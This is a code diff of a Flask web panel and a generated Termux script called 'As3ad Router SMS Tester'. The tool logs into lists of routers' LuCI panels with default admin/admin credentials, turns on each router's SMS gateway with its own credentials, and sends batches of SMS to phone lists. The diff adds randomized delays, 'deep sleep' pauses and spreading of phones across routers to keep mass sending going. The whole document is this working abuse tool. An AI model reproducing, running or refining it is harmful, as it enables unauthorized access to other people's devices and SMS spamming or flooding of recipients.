-    sum + (l.results || []).filter(r => r.ok).length, 0);
+  const totalSent = logs.reduce((sum, l) => sum + (l.total_sent || 0), 0);
+  const totalOk = logs.reduce((sum, l) => sum + (l.total_ok || 0), 0);
 
   document.getElementById('logsInfo').innerHTML =
-    `<b>Total:</b> ${totalTargets} router(s) processed | ` +
-    `<b>Sends:</b> ${totalSends} | ` +
+    `<b>Routers Processed:</b> ${totalTargets} | ` +
+    `<b>Total SMS Sent:</b> ${totalSent} | ` +
     `<b style="color:var(--success)">✅ OK:</b> ${totalOk} | ` +
-    `<b style="color:var(--danger)">❌ Failed:</b> ${totalSends - totalOk}`;
+    `<b style="color:var(--danger)">❌ Failed:</b> ${totalSent - totalOk}`;
 
   const container = document.getElementById('logsContainer');
   if(!logs.length){
@@ -1099,93 +992,39 @@ async function loadLogs(){
     return;
   }
 
-  // Group logs by target in JS to display them nicely as each batch finishes
-  const groupedLogs = {};
-  logs.forEach(log => {
-    if(!groupedLogs[log.target]) {
-      groupedLogs[log.target] = { ...log, allResults: [], completedBatches: new Set() };
-    }
-    groupedLogs[log.target].ts = log.ts; // latest timestamp
-    groupedLogs[log.target].allResults.push(...(log.results || []));
-    groupedLogs[log.target].completedBatches.add(log.batch);
-    if(log.total_batches) groupedLogs[log.target].total_batches = log.total_batches;
-  });
+  container.innerHTML = logs.map(log => {
+    let badgeClass = 'badge-ok';
+    if(log.total_ok === 0) badgeClass = 'badge-fail';
+    else if(log.total_ok < log.total_sent) badgeClass = 'badge-partial';
 
-  const displayLogs = Object.values(groupedLogs).sort((a, b) => b.ts.localeCompare(a.ts));
+    const batchStr = log.total_batches > 1 ? `(Batch ${log.batches_completed}/${log.total_batches})` : '';
 
-  container.innerHTML = displayLogs.map(log => {
-    const results = log.allResults || [];
-    const okCount = results.filter(r => r.ok).length;
-    const total = results.length;
-    let statusClass = 'status-ok';
-    if(okCount === 0) statusClass = 'status-fail';
-    else if(okCount < total) statusClass = 'status-partial';
-
-    const modeClass = log.mode === 'text' ? 'mode-text' : 'mode-number';
-    const modeLabel = log.mode === 'text' ? 'Text' : 'Number';
-    const batchInfo = log.total_batches ? `${log.completedBatches.size}/${log.total_batches}` : '';
-
-    const rows = results.map(r =>
-      `<tr>
-        <td>${r.phone}</td>
-        <td class="text-cell">${r.text !== undefined ? '“' + escapeHtml(r.text) + '”' : '-'}</td>
-        <td>${r.batch || 1}</td>
-        <td>${r.round || 1}</td>
-        <td class="${r.ok ? 'ok' : 'fail'}">${r.ok ? '✅ OK' : '❌ FAIL'}</td>
-      </tr>`
-    ).join('');
-
-    return `<details class="log-entry" open>
-      <summary>
-        <span class="seq">#${log.seq}</span>
-        <span class="target">${log.target}</span>
-        <span class="mode-badge ${modeClass}">${modeLabel}</span>
-        ${batchInfo ? `<span class="batch-badge">📦 ${batchInfo}</span>` : ''}
-        <span class="status-badge ${statusClass}">${okCount}/${total} OK</span>
-        <span class="ts">${log.ts}</span>
-      </summary>
-      <table class="results-table">
-        <thead>
-          <tr><th>Phone</th><th>Text Sent</th><th>Batch</th><th>Round</th><th>Status</th></tr>
-        </thead>
-        <tbody>${rows}</tbody>
-      </table>
-    </details>`;
+    return `<div class="log-item">
+      <span class="seq">#${log.seq}</span>
+      <span class="target">${log.target}</span>
+      <span class="badge badge-connect">🔗 Connected</span>
+      <span class="badge ${badgeClass}">SMS: ${log.total_ok}/${log.total_sent} ${batchStr}</span>
+      <span class="ts">${log.ts}</span>
+    </div>`;
   }).join('');
 }
 
-function escapeHtml(s){
-  return String(s).replace(/[&<>"']/g, c => ({
-    '&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'
-  }[c]));
-}
-
-function expandAll(){ document.querySelectorAll('.log-entry').forEach(d => d.open = true); }
-function collapseAll(){ document.querySelectorAll('.log-entry').forEach(d => d.open = false); }
-
 async function clearLogs(){
-  if(!confirm('Delete all operations logs? This cannot be undone.')) return;
+  if(!confirm('Delete all operations logs?')) return;
   await fetch('/api/clear-logs', {method:'POST'});
   loadLogs();
 }
 
 function exportLogs(){ window.location.href = '/api/export-logs'; }
 
-// Auto-refresh logs every 3 seconds
-function startPolling(){
-  loadLogs();
-  if(pollInterval) clearInterval(pollInterval);
-  pollInterval = setInterval(loadLogs, 3000);
-}
-
-startPolling();
+setInterval(loadLogs, 3000);
+loadLogs();
 </script>
 </body>
 </html>
 """
 
 # ====================== Routes ======================
-
 @app.route("/")
 def index():
     if not session.get("logged_in"):
@@ -1214,7 +1053,6 @@ def logout():
     return redirect(url_for("login"))
 
 # ---------- Targets ----------
-
 @app.route("/api/save-targets", methods=["POST"])
 def api_save_targets():
     lines = []
@@ -1228,8 +1066,7 @@ def api_save_targets():
     cleaned = []
     for l in lines:
         n = normalize_target(l)
-        if n:
-            cleaned.append(n)
+        if n: cleaned.append(n)
     cleaned = list(dict.fromkeys(cleaned))
     with open(TARGETS_FILE, "w", encoding="utf-8") as fh:
         fh.write("\n".join(cleaned) + "\n")
@@ -1241,7 +1078,6 @@ def api_targets():
     return jsonify({"targets": targets, "checked": list(load_checked())})
 
 # ---------- Phones ----------
-
 @app.route("/api/phones")
 def api_phones():
     return jsonify({"phones": load_lines(PHONES_FILE)})
@@ -1258,7 +1094,6 @@ def api_save_phones():
     return jsonify({"message": f"Saved {len(cleaned)} phone(s)", "count": len(cleaned)})
 
 # ---------- Texts ----------
-
 @app.route("/api/texts")
 def api_texts():
     return jsonify({"texts": load_lines(TEXTS_FILE)})
@@ -1279,7 +1114,6 @@ def api_clear_texts():
     return jsonify({"status": "cleared"})
 
 # ---------- Logs ----------
-
 @app.route("/api/logs")
 def api_logs():
     ops = load_operations()
@@ -1287,102 +1121,68 @@ def api_logs():
     for op in ops:
         target = op.get("target")
         if not target: continue
-        
         if target not in grouped:
             grouped[target] = {
-                "target": target,
-                "seq": op.get("seq"),
-                "mode": op.get("mode"),
-                "ts": op.get("ts"),
-                "total_batches": op.get("total_batches", 1),
-                "batches_completed": set(),
-                "results": []
+                "target": target, "seq": op.get("seq"), "mode": op.get("mode"), "ts": op.get("ts"),
+                "total_sent": 0, "total_ok": 0, "batches_completed": 0, "total_batches": op.get("total_batches", 1)
             }
-        
-        # Update latest info
         grouped[target]["ts"] = op.get("ts")
-        grouped[target]["mode"] = op.get("mode")
         grouped[target]["total_batches"] = max(grouped[target]["total_batches"], op.get("total_batches", 1))
-        
-        # Add batch info
-        if "batch" in op:
-            grouped[target]["batches_completed"].add(op["batch"])
-            
-        grouped[target]["results"].extend(op.get("results", []))
-
-    result = []
-    for t, g in grouped.items():
-        g["batches_completed"] = len(g["batches_completed"])
-        result.append(g)
-        
+        results = op.get("results", [])
+        grouped[target]["total_sent"] += len(results)
+        grouped[target]["total_ok"] += sum(1 for r in results if r["ok"])
+        if "batch" in op: grouped[target]["batches_completed"] += 1
+    result = list(grouped.values())
     result.sort(key=lambda x: x["ts"] or "", reverse=True)
     return jsonify({"logs": result})
 
 @app.route("/api/clear-logs", methods=["POST"])
 def api_clear_logs():
-    if os.path.exists(OPERATIONS_FILE):
-        os.remove(OPERATIONS_FILE)
+    if os.path.exists(OPERATIONS_FILE): os.remove(OPERATIONS_FILE)
     return jsonify({"status": "cleared"})
 
 @app.route("/api/export-logs")
 def api_export_logs():
-    if not os.path.exists(OPERATIONS_FILE):
-        return "No logs available", 404
-    with open(OPERATIONS_FILE, "r", encoding="utf-8") as f:
-        content = f.read()
-    return Response(
-        content,
-        mimetype="application/x-ndjson",
-        headers={"Content-Disposition": "attachment;filename=operations_log.jsonl"}
-    )
+    if not os.path.exists(OPERATIONS_FILE): return "No logs available", 404
+    with open(OPERATIONS_FILE, "r", encoding="utf-8") as f: content = f.read()
+    return Response(content, mimetype="application/x-ndjson", headers={"Content-Disposition": "attachment;filename=operations_log.jsonl"})
 
 # ---------- Job ----------
-
 @app.route("/api/start", methods=["POST"])
 def api_start():
     if current_job.get("running"):
         return jsonify({"error": "A job is already running"}), 400
     data = request.json or {}
 
-    raw_phones = data.get("phones", None)
-    if raw_phones is None:
-        raw_phones = load_lines(PHONES_FILE)
-    phones = [normalize_phone(p) for p in raw_phones]
-    phones = [p for p in phones if p]
+    raw_phones = data.get("phones", [])
+    phones = [normalize_phone(p) for p in raw_phones if normalize_phone(p)]
     phones = list(dict.fromkeys(phones))
-    if not phones:
-        return jsonify({"error": "At least one phone number is required"}), 400
-
-    with open(PHONES_FILE, "w", encoding="utf-8") as fh:
-        fh.write("\n".join(phones) + "\n")
+    if not phones: return jsonify({"error": "Phone numbers required"}), 400
+    with open(PHONES_FILE, "w", encoding="utf-8") as fh: fh.write("\n".join(phones) + "\n")
 
     if not os.path.exists(TARGETS_FILE) or not load_lines(TARGETS_FILE):
-        return jsonify({"error": "No targets found. Please save targets first"}), 400
+        return jsonify({"error": "No targets found."}), 400
 
-    messages_per_ip   = max(1, min(20, int(data.get("messages_per_ip", 1))))
-    workers           = max(1, min(8,  int(data.get("workers", 4))))
-    delay_min         = max(3,          int(data.get("delay_min", 8)))
-    delay_max         = max(delay_min + 1, int(data.get("delay_max", 18)))
-    phones_per_batch  = max(1, min(50, int(data.get("phones_per_batch", 5))))
-    batch_delay_min   = max(1,          int(data.get("batch_delay_min", 10)))
-    batch_delay_max   = max(batch_delay_min + 1, int(data.get("batch_delay_max", 20)))
-    selected_targets  = data.get("selected_targets", None)
+    messages_per_ip = max(1, min(20, int(data.get("messages_per_ip", 1))))
+    workers = max(1, min(4, int(data.get("workers", 1))))
+    phones_per_batch = max(1, min(10, int(data.get("phones_per_batch", 4))))
+    batch_delay_min = max(10, int(data.get("batch_delay_min", 30)))
+    batch_delay_max = max(batch_delay_min + 5, int(data.get("batch_delay_max", 45)))
+    deep_sleep_after = max(0, int(data.get("deep_sleep_after", 0)))
+    deep_sleep_min = max(30, int(data.get("deep_sleep_min", 180)))
+    deep_sleep_max = max(deep_sleep_min + 30, int(data.get("deep_sleep_max", 240)))
+    distribute_phones = bool(data.get("distribute_phones", True))
+    selected_targets = data.get("selected_targets", None)
 
     t = threading.Thread(
         target=run_job,
-        args=(
-            phones, messages_per_ip, workers, delay_min, delay_max,
-            phones_per_batch, batch_delay_min, batch_delay_max,
-            selected_targets
-        ),
+        args=(phones, messages_per_ip, workers, 10, 20, phones_per_batch, 
+              batch_delay_min, batch_delay_max, deep_sleep_after, 
+              deep_sleep_min, deep_sleep_max, distribute_phones, selected_targets),
         daemon=True
     )
     t.start()
-    return jsonify({
-        "status": "started",
-        "phones": len(phones),
-        "phones_per_batch": phones_per_batch,
-    })
+    return jsonify({"status": "started"})
 
 @app.route("/api/stop", methods=["POST"])
 def api_stop():
@@ -1393,13 +1193,8 @@ def api_stop():
 @app.route("/api/reset", methods=["POST"])
 def api_reset():
     for f in (CHECKED_FILE, SUCCESS_FILE, JOB_STATUS_FILE):
-        if os.path.exists(f):
-            os.remove(f)
-    current_job.update({
-        "running": False, "stop_requested": False,
-        "total": 0, "done": 0, "success": 0, "failed": 0,
-        "current_target": "", "started_at": None
-    })
+        if os.path.exists(f): os.remove(f)
+    current_job.update({"running": False, "stop_requested": False, "total": 0, "done": 0, "success": 0, "failed": 0, "current_target": "", "started_at": None})
     return jsonify({"status": "reset"})
 
 @app.route("/api/status")
@@ -1420,33 +1215,31 @@ def api_status():
 
 @app.route("/api/download-success")
 def api_download_success():
-    if not os.path.exists(SUCCESS_FILE):
-        return "No results available", 404
-    with open(SUCCESS_FILE, "r", encoding="utf-8") as f:
-        content = f.read()
-    return Response(
-        content,
-        mimetype="text/plain",
-        headers={"Content-Disposition": "attachment;filename=sms_success.txt"}
-    )
+    if not os.path.exists(SUCCESS_FILE): return "No results available", 404
+    with open(SUCCESS_FILE, "r", encoding="utf-8") as f: content = f.read()
+    return Response(content, mimetype="text/plain", headers={"Content-Disposition": "attachment;filename=sms_success.txt"})
 
 @app.route("/api/termux-script")
 def api_termux_script():
     phones = load_lines(PHONES_FILE) or ["+972500000000"]
     texts = load_lines(TEXTS_FILE)
     msg_per = current_job.get("messages_per_ip", 1)
-    workers = current_job.get("workers", 4)
-    dmin = current_job.get("delay_min", 8)
-    dmax = current_job.get("delay_max", 18)
-    ppb = current_job.get("phones_per_batch", 5)
-    bdmin = current_job.get("batch_delay_min", 10)
-    bdmax = current_job.get("batch_delay_max", 20)
+    workers = current_job.get("workers", 1)
+    dmin = 10
+    dmax = 20
+    ppb = current_job.get("phones_per_batch", 4)
+    bdmin = current_job.get("batch_delay_min", 30)
+    bdmax = current_job.get("batch_delay_max", 45)
+    ds_after = current_job.get("deep_sleep_after", 5)
+    ds_min = current_job.get("deep_sleep_min", 180)
+    ds_max = current_job.get("deep_sleep_max", 240)
+    dist = current_job.get("distribute_phones", True)
 
     script = f'''#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# As3ad Router SMS Tester - Termux Version
+# As3ad Router SMS Tester - Termux Version (Marathon + Load Balancing)
 
-import os, sys, time, random
+import os, sys, time, random, math
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
 try:
@@ -1465,6 +1258,11 @@ DELAY_MAX = {dmax}
 PHONES_PER_BATCH = {ppb}
 BATCH_DELAY_MIN = {bdmin}
 BATCH_DELAY_MAX = {bdmax}
+DEEP_SLEEP_AFTER = {ds_after}
+DEEP_SLEEP_MIN = {ds_min}
+DEEP_SLEEP_MAX = {ds_max}
+DISTRIBUTE = {dist}
+
 ROUTER_USER = "admin"
 ROUTER_PASS = "admin"
 SMS_USER = "smsuser"
@@ -1505,10 +1303,9 @@ def login(session, host, port):
         try:
             base = f"{{proto}}://{{host}}:{{port}}"
             url = f"{{base}}/cgi-bin/luci"
-            r = session.post(url,
-                data={{"luci_username": ROUTER_USER, "luci_password": ROUTER_PASS}},
+            r = session.post(url, data={{"luci_username": ROUTER_USER, "luci_password": ROUTER_PASS}},
                 headers={{"Content-Type": "application/x-www-form-urlencoded", "Origin": base, "Referer": url}},
-                timeout=12, allow_redirects=False, verify=False)
+                timeout=45, allow_redirects=False, verify=False)
             if r.status_code in (301, 302):
                 loc = r.headers.get("Location", "")
                 if "stok=" in loc:
@@ -1521,7 +1318,7 @@ def login(session, host, port):
 def enable_gw(session, proto, host, port, stok):
     base = f"{{proto}}://{{host}}:{{port}}"
     url = f"{{base}}/cgi-bin/luci/;stok={{stok}}/admin/services/sms/smsgateway"
-    try: session.get(url + "/", timeout=8, verify=False)
+    try: session.get(url + "/", timeout=45, verify=False)
     except: pass
     try:
         files = {{
@@ -1529,17 +1326,7 @@ def enable_gw(session, proto, host, port, stok):
             "cbid.sms.gateway.enabled": (None, "1"), "cbid.sms.gateway.username": (None, SMS_USER),
             "cbid.sms.gateway.password": (None, SMS_PASS), "cbi.apply": (None, "Save & Apply")
         }}
-        r = session.post(url, files=files, timeout=15, verify=False)
-        if r.status_code == 200: return True
-    except: pass
-    try:
-        data = {{
-            "cbi.submit": "1", "cbi.cbe.sms.gateway.enabled": "1",
-            "cbid.sms.gateway.enabled": "1", "cbid.sms.gateway.username": SMS_USER,
-            "cbid.sms.gateway.password": SMS_PASS, "cbi.apply": "Save & Apply"
-        }}
-        r = session.post(url, data=data,
-            headers={{"Content-Type": "application/x-www-form-urlencoded"}}, timeout=15, verify=False)
+        r = session.post(url, files=files, timeout=45, verify=False)
         if r.status_code == 200: return True
     except: pass
     return False
@@ -1547,25 +1334,28 @@ def enable_gw(session, proto, host, port, stok):
 def send_sms(session, proto, host, port, phone, text):
     url = f"{{proto}}://{{host}}:{{port}}/cgi-bin/sms_send"
     try:
-        r = session.get(url, params={{
-            "username": SMS_USER, "password": SMS_PASS,
-            "number": phone, "text": text
-        }}, timeout=12, verify=False)
+        r = session.get(url, params={{"username": SMS_USER, "password": SMS_PASS, "number": phone, "text": text}}, timeout=45, verify=False)
+        return r.status_code == 200, (r.text or "")[:120]
+    except Exception as e:
+        return False, str(e)[:120]
+
+def check_alive(session, proto, host, port):
+    try:
+        r = session.get(f"{{proto}}://{{host}}:{{port}}/cgi-bin/luci", timeout=15, verify=False)
         return r.status_code == 200
     except: return False
 
-def process(target, seq_num):
+def process(target, seq_num, assigned_phones):
     full = normalize(target)
     if not full: return full, False, "INVALID"
+    if not assigned_phones: return full, True, "NO PHONES"
+    
     host, port = full.split(":")
     s = requests.Session(); s.verify = False
     proto, stok = login(s, host, port)
     if not stok: return full, False, "LOGIN FAIL"
-    if not enable_gw(s, proto, host, port, stok):
-        time.sleep(1)
-        if not enable_gw(s, proto, host, port, stok):
-            return full, False, "GATEWAY FAIL"
-    time.sleep(1.2)
+    if not enable_gw(s, proto, host, port, stok): return full, False, "GATEWAY FAIL"
+    time.sleep(5)
 
     mode = "text" if TEXTS else "number"
     round_texts = []
@@ -1576,7 +1366,7 @@ def process(target, seq_num):
         else:
             round_texts.append(str(seq_num) if MSG_PER_IP == 1 else f"{{seq_num}}-{{i+1}}")
 
-    batches = [PHONES[i:i+PHONES_PER_BATCH] for i in range(0, len(PHONES), PHONES_PER_BATCH)]
+    batches = [assigned_phones[i:i+PHONES_PER_BATCH] for i in range(0, len(assigned_phones), PHONES_PER_BATCH)]
 
     ok_c = 0
     total = 0
@@ -1585,18 +1375,23 @@ def process(target, seq_num):
             batch_ok = 0
             for phone in batch:
                 total += 1
-                if send_sms(s, proto, host, port, phone, text):
-                    ok_c += 1
-                    batch_ok += 1
-                time.sleep(0.5)
+                ok, err = send_sms(s, proto, host, port, phone, text)
+                if not ok and ("timed out" in err or "Timeout" in err or "Connection" in err):
+                    print(f"  #{{seq_num}} {{full}} Timeout! Cooling down for 2 mins...")
+                    time.sleep(120)
+                    if not check_alive(s, proto, host, port): time.sleep(60)
+                if ok:
+                    ok_c += 1; batch_ok += 1
+                time.sleep(5)
             
-            # Print progress after every batch
             print(f"  #{{seq_num}} {{full}} | Batch {{batch_idx+1}}/{{len(batches)}} -> {{batch_ok}}/{{len(batch)}} OK")
             
             if batch_idx < len(batches) - 1:
                 time.sleep(random.uniform(BATCH_DELAY_MIN, BATCH_DELAY_MAX))
-        if i < len(round_texts) - 1:
-            time.sleep(random.uniform(DELAY_MIN, DELAY_MAX))
+            
+            if DEEP_SLEEP_AFTER > 0 and (batch_idx + 1) % DEEP_SLEEP_AFTER == 0 and batch_idx < len(batches) - 1:
+                print(f"  #{{seq_num}} Deep Sleep for {{DEEP_SLEEP_MIN}}s...")
+                time.sleep(random.uniform(DEEP_SLEEP_MIN, DEEP_SLEEP_MAX))
 
     if ok_c > 0: return full, True, f"SENT {{ok_c}}/{{total}} (id={{seq_num}})"
     return full, False, "SMS FAIL"
@@ -1612,15 +1407,27 @@ def main():
         if key: seq_map[key] = i + 1
     done = load_checked()
     rem = [t for t in all_t if normalize(t) not in done]
-    mode = "TEXT ({{}} texts)".format(len(TEXTS)) if TEXTS else "NUMBER"
-    print(f"Total: {{len(all_t)}} | Done: {{len(done)}} | Remaining: {{len(rem)}}")
-    print(f"Phones: {{len(PHONES)}} | Per batch: {{PHONES_PER_BATCH}} | Msg/ip: {{MSG_PER_IP}} | Mode: {{mode}}")
+    
     if not rem:
         print("Nothing to do.")
         return
+        
+    target_phones_map = {{}}
+    if DISTRIBUTE and len(rem) > 0:
+        chunk_size = math.ceil(len(PHONES) / len(rem))
+        for idx, t in enumerate(rem):
+            target_phones_map[t] = PHONES[idx*chunk_size : (idx+1)*chunk_size]
+    else:
+        for t in rem:
+            target_phones_map[t] = PHONES
+
+    mode = "TEXT ({{}} texts)".format(len(TEXTS)) if TEXTS else "NUMBER"
+    print(f"Total: {{len(all_t)}} | Done: {{len(done)}} | Remaining: {{len(rem)}}")
+    print(f"Phones: {{len(PHONES)}} | Per batch: {{PHONES_PER_BATCH}} | Mode: {{mode}} | Load Balance: {{DISTRIBUTE}}")
+    
     succ = 0
     with ThreadPoolExecutor(max_workers=WORKERS) as ex:
-        futs = {{ex.submit(process, t, seq_map.get(normalize(t), 0)): t for t in rem}}
+        futs = {{ex.submit(process, t, seq_map.get(normalize(t), 0), target_phones_map[t]): t for t in rem}}
         for fut in as_completed(futs):
             t, ok, msg = fut.result()
             append(CHECKED_FILE, t)
@@ -1635,11 +1442,7 @@ def main():
 if __name__ == "__main__":
     main()
 '''
-    return Response(
-        script,
-        mimetype="text/x-python",
-        headers={"Content-Disposition": "attachment;filename=router_tester_termux.py"}
-    )
+    return Response(script, mimetype="text/x-python", headers={"Content-Disposition": "attachment;filename=router_tester_termux.py"})
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 10000))
